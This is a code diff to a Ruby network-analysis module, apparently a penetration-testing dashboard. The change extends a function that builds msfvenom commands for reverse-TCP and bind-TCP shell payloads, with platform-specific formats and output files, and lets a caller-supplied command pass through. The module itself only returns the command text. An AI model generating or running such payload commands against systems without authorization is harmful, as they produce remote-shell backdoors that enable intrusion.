@@ -370,6 +370,9 @@ module NetworkAnalyzer
               exploit: (STATE[:exploit_tests] || {}).values.uniq,
               remote: (STATE[:remote_sessions] || {}).values
             },
+            nmap: (STATE[:nmap_results] || {}).values.last(30),
+            auxiliary: (STATE[:auxiliary_results] || {}).values.last(40),
+            payloads: (STATE[:payloads] || []).last(50),
             ping: (STATE[:ping_results] || {}).values,
             http: (STATE[:http_tests] || {}).values,
             dns: (STATE[:dns_tests] || []),
@@ -2229,19 +2232,29 @@ module NetworkAnalyzer
       lhost = '127.0.0.1' if lhost.empty?
       lport = (options[:lport] || options['lport'] || 4444).to_i
       lport = 4444 unless lport.between?(1, 65_535)
+      platform = safe_text((options[:platform] || options['platform'] || 'windows').to_s, 40)
+      arch     = safe_text((options[:arch] || options['arch'] || 'x64').to_s, 20)
+      file     = safe_text((options[:file] || options['file']).to_s, 120)
 
-      cmd = if type == 'bind_tcp'
-              "msfvenom -p #{mod} LPORT=#{lport} -f exe"
+      given = safe_text((options[:command] || options['command']).to_s, 600).strip
+      fmt_flag = platform.downcase == 'linux' ? '-f elf' : (platform.downcase == 'macos' ? '-f macho' : '-f exe')
+      cmd = if !given.empty?
+              given
+            elsif type == 'bind_tcp'
+              "msfvenom -p #{mod} LPORT=#{lport} #{fmt_flag}" + (file.empty? ? '' : " -o #{file}")
             else
-              "msfvenom -p #{mod} LHOST=#{lhost} LPORT=#{lport} -f exe"
+              "msfvenom -p #{mod} LHOST=#{lhost} LPORT=#{lport} #{fmt_flag}" + (file.empty? ? '' : " -o #{file}")
             end
 
       result = {
-        mode: 'command_only', type: type, payload: mod, command: cmd,
+        mode: 'command_only', type: type, payload: mod, platform: platform, arch: arch,
+        lhost: (type == 'bind_tcp' ? nil : lhost), lport: lport,
+        output_file: file.empty? ? nil : file, command: cmd,
         artifact: nil, generated: false,
         note: 'Bu bölüm yalnızca gerçek msfvenom komutunu üretir; dosya oluşturmaz, indirmez veya çalıştırmaz. Yetkili ortamda msfvenom ile çalıştırın.'
       }
       STATE_MUTEX.synchronize { STATE[:payloads] << result }
+      STATE_MUTEX.synchronize { STATE[:payloads].shift while STATE[:payloads].length > 200 }
       result
     end
 
@@ -2276,7 +2289,6 @@ module NetworkAnalyzer
       results[:end_time] = Time.now.to_f
       results[:duration] = (results[:end_time] - started).round(3)
       STATE_MUTEX.synchronize do
-        STATE[:auxiliary_results][module_name.to_sym] = results
         STATE[:auxiliary_results][task_id.to_s] = results if task_id
       end
       results
